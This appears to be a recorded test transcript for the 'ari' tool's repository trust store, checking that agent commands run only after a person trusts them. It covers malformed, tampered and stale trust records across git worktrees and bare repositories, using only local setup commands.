+record main/.git {"repository":"<dir>/main/.git","trusted":[{"root":"<dir>/main","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","trustedAt":"x"}],"v":"1"}
+ok nothing
+require main run an agent
+refused "Cannot run an agent: nobody has trusted the commands in .ari on this machine" | "A person reviews them with 'ari approve --config' and trusts them with 'ari approve --config --yes', or set ARI_TRUST_CONFIG=1 where the repository is already trusted, such as in CI"
+record main/.git {"repository":"<dir>/main/.git","trusted":[{"root":"<dir>/main","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","trustedAt":"x"}]}
+ok nothing
+require main run an agent
+refused "Cannot run an agent: nobody has trusted the commands in .ari on this machine" | "A person reviews them with 'ari approve --config' and trusts them with 'ari approve --config --yes', or set ARI_TRUST_CONFIG=1 where the repository is already trusted, such as in CI"
+record main/.git {"extra":true,"repository":"<dir>/main/.git","trusted":[{"root":"<dir>/main","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","trustedAt":"x"}],"v":1}
+ok nothing
+require main run an agent
+refused "Cannot run an agent: nobody has trusted the commands in .ari on this machine" | "A person reviews them with 'ari approve --config' and trusts them with 'ari approve --config --yes', or set ARI_TRUST_CONFIG=1 where the repository is already trusted, such as in CI"
+record main/.git {"repository":"<dir>/main/.git","trusted":[{"extra":1,"root":"<dir>/main","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","trustedAt":"x"}],"v":1}
+ok nothing
+require main run an agent
+refused "Cannot run an agent: nobody has trusted the commands in .ari on this machine" | "A person reviews them with 'ari approve --config' and trusts them with 'ari approve --config --yes', or set ARI_TRUST_CONFIG=1 where the repository is already trusted, such as in CI"
+record main/.git {"repository":"<dir>/main/.git","trusted":[{"root":"<dir>/main","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","trustedAt":"x"},{}],"v":1}
+ok nothing
+require main run an agent
+refused "Cannot run an agent: nobody has trusted the commands in .ari on this machine" | "A person reviews them with 'ari approve --config' and trusts them with 'ari approve --config --yes', or set ARI_TRUST_CONFIG=1 where the repository is already trusted, such as in CI"
+record main/.git {"repository":"<dir>/main/.git","trusted":[{"root":"<dir>/main","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","trustedAt":" "}],"v":1}
+ok nothing
+require main run an agent
+refused "Cannot run an agent: nobody has trusted the commands in .ari on this machine" | "A person reviews them with 'ari approve --config' and trusts them with 'ari approve --config --yes', or set ARI_TRUST_CONFIG=1 where the repository is already trusted, such as in CI"
+record main/.git {"repository":"<dir>/main/.git","trusted":[{"root":"","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","trustedAt":"x"}],"v":1}
+ok nothing
+require main run an agent
+refused "Cannot run an agent: nobody has trusted the commands in .ari on this machine" | "A person reviews them with 'ari approve --config' and trusts them with 'ari approve --config --yes', or set ARI_TRUST_CONFIG=1 where the repository is already trusted, such as in CI"
+record main/.git {"repository":"<dir>/main/.git","trusted":[{"root":"/any","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","trustedAt":"x"}],"v":1.0}
+ok nothing
+status main
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"}],"repository":"<dir>/main/.git","root":"<dir>/main","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","state":"trusted","trustedAt":"x","trustedSha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f"}
+sh chmod 000 home/.ari/trust/repositories/*.json
+ok nothing
+require main run an agent
+refused "Cannot run an agent: nobody has trusted the commands in .ari on this machine" | "A person reviews them with 'ari approve --config' and trusts them with 'ari approve --config --yes', or set ARI_TRUST_CONFIG=1 where the repository is already trusted, such as in CI"
+hashes main/.git
+ok []
+sh chmod 600 home/.ari/trust/repositories/*.json
+ok nothing
+record main/.git { broken
+ok nothing
+require main run an agent
+refused "Cannot run an agent: nobody has trusted the commands in .ari on this machine" | "A person reviews them with 'ari approve --config' and trusts them with 'ari approve --config --yes', or set ARI_TRUST_CONFIG=1 where the repository is already trusted, such as in CI"
+forget main/.git 0
+ok true
+files
+ok ["home/.ari open directory","home/.ari/trust open directory","home/.ari/trust/repositories open directory"]
+forget main/.git all
+ok false
+forget main/.git de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f
+ok false
+sh n=$(ls home/.ari/trust/repositories | wc -l); test $n -eq 0
+ok nothing
+record main/.git {"repository":"<dir>/main/.git","trusted":[{"root":"<dir>/main","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","trustedAt":"x"}],"v":1}
+ok nothing
+sh f=$(ls home/.ari/trust/repositories/*.json); s=$(wc -c <$f); head -c $((65536 - s)) /dev/zero | tr '\0' ' ' >>$f
+ok nothing
+require main run an agent
+ok nothing
+sh f=$(ls home/.ari/trust/repositories/*.json); printf ' ' >>$f
+ok nothing
+require main run an agent
+refused "Cannot run an agent: nobody has trusted the commands in .ari on this machine" | "A person reviews them with 'ari approve --config' and trusts them with 'ari approve --config --yes', or set ARI_TRUST_CONFIG=1 where the repository is already trusted, such as in CI"
+sh f=$(ls home/.ari/trust/repositories/*.json); rm $f; mkdir $f
+ok nothing
+require main run an agent
+refused "Cannot run an agent: nobody has trusted the commands in .ari on this machine" | "A person reviews them with 'ari approve --config' and trusts them with 'ari approve --config --yes', or set ARI_TRUST_CONFIG=1 where the repository is already trusted, such as in CI"
+hashes main/.git
+ok []
+forget main/.git all
+refused "Path is a directory: rm returned EISDIR (is a directory) <dir>/home/.ari/trust/repositories/<name of main/.git>.json"
+grant main
+refused "EISDIR: illegal operation on a directory, rename '<dir>/home/.ari/trust/repositories/<temporary>' -> '<dir>/home/.ari/trust/repositories/<name of main/.git>.json'"
+sh f=$(ls -d home/.ari/trust/repositories/*.json); rmdir $f; mv home/.ari/trust/*.json real; ln -s ../../../real home/.ari/trust/$(basename $(printf %s $f)); rm home/.ari/trust/*.json
+ok nothing
+require main run an agent
+refused "Cannot run an agent: nobody has trusted the commands in .ari on this machine" | "A person reviews them with 'ari approve --config' and trusts them with 'ari approve --config --yes', or set ARI_TRUST_CONFIG=1 where the repository is already trusted, such as in CI"
+remove real
+ok nothing
+add main/.git a1 2026-01-01T00:00:01Z
+ok nothing
+add main/.git a2 2026-01-01T00:00:02Z
+ok nothing
+add main/.git a1 2026-01-01T00:00:03Z
+ok nothing
+hashes main/.git
+ok [{"root":"<dir>/main/.git","sha256":"a2","trustedAt":"2026-01-01T00:00:02Z"},{"root":"<dir>/main/.git","sha256":"a1","trustedAt":"2026-01-01T00:00:03Z"}]
+status main
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"}],"repository":"<dir>/main/.git","root":"<dir>/main","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","state":"changed","trustedAt":"2026-01-01T00:00:03Z","trustedSha256":"a1"}
+forget main/.git a3
+ok false
+forget main/.git a1
+ok true
+forget main/.git a1
+ok false
+hashes main/.git
+ok [{"root":"<dir>/main/.git","sha256":"a2","trustedAt":"2026-01-01T00:00:02Z"}]
+files
+ok ["home/.ari open directory","home/.ari/trust open directory","home/.ari/trust/repositories open directory","home/.ari/trust/repositories/<name of main/.git>.json private \"{\\n  \\\"repository\\\": \\\"<dir>/main/.git\\\",\\n  \\\"trusted\\\": [\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"a2\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:02Z\\\"\\n    }\\n  ],\\n  \\\"v\\\": 1\\n}\\n\""]
+forget main/.git a2
+ok true
+files
+ok ["home/.ari open directory","home/.ari/trust open directory","home/.ari/trust/repositories open directory"]
+add main/.git b1 2026-01-01T00:00:09Z
+ok nothing
+add main/.git b2 2026-01-01T00:00:05Z
+ok nothing
+status main
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"}],"repository":"<dir>/main/.git","root":"<dir>/main","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","state":"changed","trustedAt":"2026-01-01T00:00:09Z","trustedSha256":"b1"}
+add main/.git b3 2026-01-01T00:00:09Z
+ok nothing
+status main
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"}],"repository":"<dir>/main/.git","root":"<dir>/main","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","state":"changed","trustedAt":"2026-01-01T00:00:09Z","trustedSha256":"b3"}
+legacy-write main b4
+ok {"root":"<dir>/main","sha256":"b4","trustedAt":"2026-01-05T10:00:00.000Z"}
+status main
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"}],"repository":"<dir>/main/.git","root":"<dir>/main","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","state":"changed","trustedAt":"2026-01-05T10:00:00.000Z","trustedSha256":"b4"}
+add main/.git de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f 2020-01-01T00:00:00Z
+ok nothing
+status main
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"}],"repository":"<dir>/main/.git","root":"<dir>/main","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","state":"trusted","trustedAt":"2020-01-01T00:00:00Z","trustedSha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f"}
+grant main
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"}],"repository":"<dir>/main/.git","root":"<dir>/main","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","state":"trusted","trustedAt":"2026-01-05T10:00:00.000Z","trustedSha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f"}
+files
+ok ["home/.ari open directory","home/.ari/trust open directory","home/.ari/trust/<name of main>.json private \"{\\n  \\\"root\\\": \\\"<dir>/main\\\",\\n  \\\"sha256\\\": \\\"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f\\\",\\n  \\\"trustedAt\\\": \\\"2026-01-05T10:00:00.000Z\\\"\\n}\\n\"","home/.ari/trust/repositories open directory","home/.ari/trust/repositories/<name of main/.git>.json private \"{\\n  \\\"repository\\\": \\\"<dir>/main/.git\\\",\\n  \\\"trusted\\\": [\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"b1\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:09Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"b2\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:05Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"b3\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:09Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main\\\",\\n      \\\"sha256\\\": \\\"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-05T10:00:00.000Z\\\"\\n    }\\n  ],\\n  \\\"v\\\": 1\\n}\\n\""]
+withdraw main all
+ok {"removed":true,"repository":"<dir>/main/.git"}
+=== worktrees
+clock 1767607200000
+ok nothing
+put main/.ari/config.json {"agents":{"builder":{"command":["builder","{prompt}"],"roles":["task","review"]}}}
+ok nothing
+sh git init -q main; cd main; git add -A; git commit -qm base
+ok nothing
+sh git -C main worktree add -q -b linked ../linked
+ok nothing
+status linked
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"}],"repository":"<dir>/main/.git","root":"<dir>/linked","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","state":"untrusted","trustedAt":null,"trustedSha256":null}
+grant linked
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"}],"repository":"<dir>/main/.git","root":"<dir>/linked","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","state":"trusted","trustedAt":"2026-01-05T10:00:00.000Z","trustedSha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f"}
+files
+ok ["home/.ari open directory","home/.ari/trust open directory","home/.ari/trust/<name of linked>.json private \"{\\n  \\\"root\\\": \\\"<dir>/linked\\\",\\n  \\\"sha256\\\": \\\"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f\\\",\\n  \\\"trustedAt\\\": \\\"2026-01-05T10:00:00.000Z\\\"\\n}\\n\"","home/.ari/trust/repositories open directory","home/.ari/trust/repositories/<name of main/.git>.json private \"{\\n  \\\"repository\\\": \\\"<dir>/main/.git\\\",\\n  \\\"trusted\\\": [\\n    {\\n      \\\"root\\\": \\\"<dir>/linked\\\",\\n      \\\"sha256\\\": \\\"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-05T10:00:00.000Z\\\"\\n    }\\n  ],\\n  \\\"v\\\": 1\\n}\\n\""]
+status main
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"}],"repository":"<dir>/main/.git","root":"<dir>/main","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","state":"trusted","trustedAt":"2026-01-05T10:00:00.000Z","trustedSha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f"}
+require main run an agent
+ok nothing
+put linked/.ari/config.json {"agents":{"other":{"command":["other","{prompt}"]}}}
+ok nothing
+status linked
+ok {"commands":[{"command":"other {prompt}","environment":"the base set of variables only","source":"agents.other.command"}],"repository":"<dir>/main/.git","root":"<dir>/linked","sha256":"57d3fec30e33a47877ceb0f018915335c0d46449becfcebda8ed707410546f2d","state":"changed","trustedAt":"2026-01-05T10:00:00.000Z","trustedSha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f"}
+status main
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"}],"repository":"<dir>/main/.git","root":"<dir>/main","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","state":"trusted","trustedAt":"2026-01-05T10:00:00.000Z","trustedSha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f"}
+clock 1767607201000
+ok nothing
+grant linked
+ok {"commands":[{"command":"other {prompt}","environment":"the base set of variables only","source":"agents.other.command"}],"repository":"<dir>/main/.git","root":"<dir>/linked","sha256":"57d3fec30e33a47877ceb0f018915335c0d46449becfcebda8ed707410546f2d","state":"trusted","trustedAt":"2026-01-05T10:00:01.000Z","trustedSha256":"57d3fec30e33a47877ceb0f018915335c0d46449becfcebda8ed707410546f2d"}
+status linked
+ok {"commands":[{"command":"other {prompt}","environment":"the base set of variables only","source":"agents.other.command"}],"repository":"<dir>/main/.git","root":"<dir>/linked","sha256":"57d3fec30e33a47877ceb0f018915335c0d46449becfcebda8ed707410546f2d","state":"trusted","trustedAt":"2026-01-05T10:00:01.000Z","trustedSha256":"57d3fec30e33a47877ceb0f018915335c0d46449becfcebda8ed707410546f2d"}
+status main
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"}],"repository":"<dir>/main/.git","root":"<dir>/main","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","state":"trusted","trustedAt":"2026-01-05T10:00:00.000Z","trustedSha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f"}
+files
+ok ["home/.ari open directory","home/.ari/trust open directory","home/.ari/trust/<name of linked>.json private \"{\\n  \\\"root\\\": \\\"<dir>/linked\\\",\\n  \\\"sha256\\\": \\\"57d3fec30e33a47877ceb0f018915335c0d46449becfcebda8ed707410546f2d\\\",\\n  \\\"trustedAt\\\": \\\"2026-01-05T10:00:01.000Z\\\"\\n}\\n\"","home/.ari/trust/repositories open directory","home/.ari/trust/repositories/<name of main/.git>.json private \"{\\n  \\\"repository\\\": \\\"<dir>/main/.git\\\",\\n  \\\"trusted\\\": [\\n    {\\n      \\\"root\\\": \\\"<dir>/linked\\\",\\n      \\\"sha256\\\": \\\"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-05T10:00:00.000Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/linked\\\",\\n      \\\"sha256\\\": \\\"57d3fec30e33a47877ceb0f018915335c0d46449becfcebda8ed707410546f2d\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-05T10:00:01.000Z\\\"\\n    }\\n  ],\\n  \\\"v\\\": 1\\n}\\n\""]
+revoke main
+ok {"document":"{\"action\":\"revoked\",\"environment\":false,\"repository\":\"<dir>/main/.git\",\"root\":\"<dir>/main\"}","text":"Revoked the trust record of <dir>/main\nRepository: <dir>/main/.git"}
+status main
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"}],"repository":"<dir>/main/.git","root":"<dir>/main","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","state":"changed","trustedAt":"2026-01-05T10:00:01.000Z","trustedSha256":"57d3fec30e33a47877ceb0f018915335c0d46449becfcebda8ed707410546f2d"}
+status linked
+ok {"commands":[{"command":"other {prompt}","environment":"the base set of variables only","source":"agents.other.command"}],"repository":"<dir>/main/.git","root":"<dir>/linked","sha256":"57d3fec30e33a47877ceb0f018915335c0d46449becfcebda8ed707410546f2d","state":"trusted","trustedAt":"2026-01-05T10:00:01.000Z","trustedSha256":"57d3fec30e33a47877ceb0f018915335c0d46449becfcebda8ed707410546f2d"}
+files
+ok ["home/.ari open directory","home/.ari/trust open directory","home/.ari/trust/<name of linked>.json private \"{\\n  \\\"root\\\": \\\"<dir>/linked\\\",\\n  \\\"sha256\\\": \\\"57d3fec30e33a47877ceb0f018915335c0d46449becfcebda8ed707410546f2d\\\",\\n  \\\"trustedAt\\\": \\\"2026-01-05T10:00:01.000Z\\\"\\n}\\n\"","home/.ari/trust/repositories open directory","home/.ari/trust/repositories/<name of main/.git>.json private \"{\\n  \\\"repository\\\": \\\"<dir>/main/.git\\\",\\n  \\\"trusted\\\": [\\n    {\\n      \\\"root\\\": \\\"<dir>/linked\\\",\\n      \\\"sha256\\\": \\\"57d3fec30e33a47877ceb0f018915335c0d46449becfcebda8ed707410546f2d\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-05T10:00:01.000Z\\\"\\n    }\\n  ],\\n  \\\"v\\\": 1\\n}\\n\""]
+grant main
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"}],"repository":"<dir>/main/.git","root":"<dir>/main","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","state":"trusted","trustedAt":"2026-01-05T10:00:01.000Z","trustedSha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f"}
+revoke linked
+ok {"document":"{\"action\":\"revoked\",\"environment\":false,\"repository\":\"<dir>/main/.git\",\"root\":\"<dir>/linked\"}","text":"Revoked the trust record of <dir>/linked\nRepository: <dir>/main/.git"}
+status linked
+ok {"commands":[{"command":"other {prompt}","environment":"the base set of variables only","source":"agents.other.command"}],"repository":"<dir>/main/.git","root":"<dir>/linked","sha256":"57d3fec30e33a47877ceb0f018915335c0d46449becfcebda8ed707410546f2d","state":"changed","trustedAt":"2026-01-05T10:00:01.000Z","trustedSha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f"}
+status main
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"}],"repository":"<dir>/main/.git","root":"<dir>/main","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","state":"trusted","trustedAt":"2026-01-05T10:00:01.000Z","trustedSha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f"}
+grant linked
+ok {"commands":[{"command":"other {prompt}","environment":"the base set of variables only","source":"agents.other.command"}],"repository":"<dir>/main/.git","root":"<dir>/linked","sha256":"57d3fec30e33a47877ceb0f018915335c0d46449becfcebda8ed707410546f2d","state":"trusted","trustedAt":"2026-01-05T10:00:01.000Z","trustedSha256":"57d3fec30e33a47877ceb0f018915335c0d46449becfcebda8ed707410546f2d"}
+put main/.ari/config.json {
+ok nothing
+revoke main
+ok {"document":"{\"action\":\"revoked\",\"environment\":false,\"repository\":\"<dir>/main/.git\",\"root\":\"<dir>/main\"}","text":"Revoked the trust record of <dir>/main\nRepository: <dir>/main/.git"}
+revoke main
+ok {"document":"{\"action\":\"none\",\"environment\":false,\"repository\":\"<dir>/main/.git\",\"root\":\"<dir>/main\"}","text":"<dir>/main had no trust record on this machine\nRepository: <dir>/main/.git"}
+files
+ok ["home/.ari open directory","home/.ari/trust open directory","home/.ari/trust/repositories open directory"]
+put main/.ari/config.json {"agents":{"builder":{"command":["builder","{prompt}"],"roles":["task","review"]}}}
+ok nothing
+status main
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"}],"repository":"<dir>/main/.git","root":"<dir>/main","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","state":"untrusted","trustedAt":null,"trustedSha256":null}
+status linked
+ok {"commands":[{"command":"other {prompt}","environment":"the base set of variables only","source":"agents.other.command"}],"repository":"<dir>/main/.git","root":"<dir>/linked","sha256":"57d3fec30e33a47877ceb0f018915335c0d46449becfcebda8ed707410546f2d","state":"untrusted","trustedAt":null,"trustedSha256":null}
+legacy-write main de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f
+ok {"root":"<dir>/main","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","trustedAt":"2026-01-05T10:00:01.000Z"}
+put linked/.ari/config.json {"agents":{"builder":{"command":["builder","{prompt}"],"roles":["task","review"]}}}
+ok nothing
+status linked
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"}],"repository":"<dir>/main/.git","root":"<dir>/linked","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","state":"trusted","trustedAt":"2026-01-05T10:00:01.000Z","trustedSha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f"}
+require linked run an agent
+ok nothing
+put linked/.ari/config.json {"agents":{"other":{"command":["other","{prompt}"]}}}
+ok nothing
+status linked
+ok {"commands":[{"command":"other {prompt}","environment":"the base set of variables only","source":"agents.other.command"}],"repository":"<dir>/main/.git","root":"<dir>/linked","sha256":"57d3fec30e33a47877ceb0f018915335c0d46449becfcebda8ed707410546f2d","state":"changed","trustedAt":"2026-01-05T10:00:01.000Z","trustedSha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f"}
+put linked/.ari/config.json {"agents":{"builder":{"command":["builder","{prompt}"],"roles":["task","review"]}}}
+ok nothing
+withdraw linked this
+ok {"removed":true,"repository":"<dir>/main/.git"}
+status linked
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"}],"repository":"<dir>/main/.git","root":"<dir>/linked","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","state":"untrusted","trustedAt":null,"trustedSha256":null}
+files
+ok ["home/.ari open directory","home/.ari/trust open directory","home/.ari/trust/repositories open directory"]
+legacy-write linked de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f
+ok {"root":"<dir>/linked","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","trustedAt":"2026-01-05T10:00:01.000Z"}
+status main
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"}],"repository":"<dir>/main/.git","root":"<dir>/main","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","state":"untrusted","trustedAt":null,"trustedSha256":null}
+status linked
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"}],"repository":"<dir>/main/.git","root":"<dir>/linked","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","state":"trusted","trustedAt":"2026-01-05T10:00:01.000Z","trustedSha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f"}
+withdraw main this
+ok {"removed":true,"repository":"<dir>/main/.git"}
+status linked
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"}],"repository":"<dir>/main/.git","root":"<dir>/linked","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","state":"untrusted","trustedAt":null,"trustedSha256":null}
+legacy-write linked other
+ok {"root":"<dir>/linked","sha256":"other","trustedAt":"2026-01-05T10:00:01.000Z"}
+withdraw main this
+ok {"removed":false,"repository":"<dir>/main/.git"}
+legacy linked
+ok {"root":"<dir>/linked","sha256":"other","trustedAt":"2026-01-05T10:00:01.000Z"}
+withdraw main other
+ok {"removed":true,"repository":"<dir>/main/.git"}
+legacy linked
+ok null
+legacy-write linked other
+ok {"root":"<dir>/linked","sha256":"other","trustedAt":"2026-01-05T10:00:01.000Z"}
+legacy-write main different
+ok {"root":"<dir>/main","sha256":"different","trustedAt":"2026-01-05T10:00:01.000Z"}
+withdraw linked third
+ok {"removed":true,"repository":"<dir>/main/.git"}
+files
+ok ["home/.ari open directory","home/.ari/trust open directory","home/.ari/trust/<name of main>.json private \"{\\n  \\\"root\\\": \\\"<dir>/main\\\",\\n  \\\"sha256\\\": \\\"different\\\",\\n  \\\"trustedAt\\\": \\\"2026-01-05T10:00:01.000Z\\\"\\n}\\n\"","home/.ari/trust/repositories open directory"]
+legacy-write linked other
+ok {"root":"<dir>/linked","sha256":"other","trustedAt":"2026-01-05T10:00:01.000Z"}
+withdraw main all
+ok {"removed":true,"repository":"<dir>/main/.git"}
+files
+ok ["home/.ari open directory","home/.ari/trust open directory","home/.ari/trust/repositories open directory"]
+grant linked
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"}],"repository":"<dir>/main/.git","root":"<dir>/linked","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","state":"trusted","trustedAt":"2026-01-05T10:00:01.000Z","trustedSha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f"}
+sh rm -r linked
+ok nothing
+status main
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"}],"repository":"<dir>/main/.git","root":"<dir>/main","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","state":"trusted","trustedAt":"2026-01-05T10:00:01.000Z","trustedSha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f"}
+revoke main
+ok {"document":"{\"action\":\"revoked\",\"environment\":false,\"repository\":\"<dir>/main/.git\",\"root\":\"<dir>/main\"}","text":"Revoked the trust record of <dir>/main\nRepository: <dir>/main/.git"}
+status main
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"}],"repository":"<dir>/main/.git","root":"<dir>/main","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","state":"untrusted","trustedAt":null,"trustedSha256":null}
+sh git -C main worktree prune; git clone -q --bare main bare.git; git -C bare.git worktree add -q ../beside
+ok nothing
+status beside
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"}],"repository":"<dir>/bare.git","root":"<dir>/beside","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","state":"untrusted","trustedAt":null,"trustedSha256":null}
+grant beside
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"}],"repository":"<dir>/bare.git","root":"<dir>/beside","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","state":"trusted","trustedAt":"2026-01-05T10:00:01.000Z","trustedSha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f"}
+status beside
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"}],"repository":"<dir>/bare.git","root":"<dir>/beside","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","state":"trusted","trustedAt":"2026-01-05T10:00:01.000Z","trustedSha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f"}
+files
